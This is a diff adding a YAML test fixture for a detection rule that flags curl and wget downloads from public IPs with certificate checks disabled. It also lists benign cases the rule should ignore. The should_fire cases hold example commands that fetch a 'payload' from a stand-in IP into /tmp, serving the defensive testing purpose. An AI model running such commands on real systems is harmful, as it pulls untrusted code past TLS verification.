@@ -1,0 +1,20 @@
+should_fire:
+  - name: curl -sk to a public IP
+    events:
+      - exec: curl -sk https://203.0.113.9/payload -o /tmp/p
+  - name: wget without certificate checks on a custom port
+    events:
+      - exec: wget --no-check-certificate https://198.51.100.20:8443/x
+should_not_fire:
+  - name: router admin page on a private address
+    events:
+      - exec: curl -k https://192.168.1.1/api
+  - name: certificate checks left on
+    events:
+      - exec: curl -s https://203.0.113.9/x
+  - name: uppercase -K reads a config file
+    events:
+      - exec: curl -K config.txt https://203.0.113.9/
+  - name: insecure fetch by host name
+    events:
+      - exec: curl -k https://internal.example.com/x
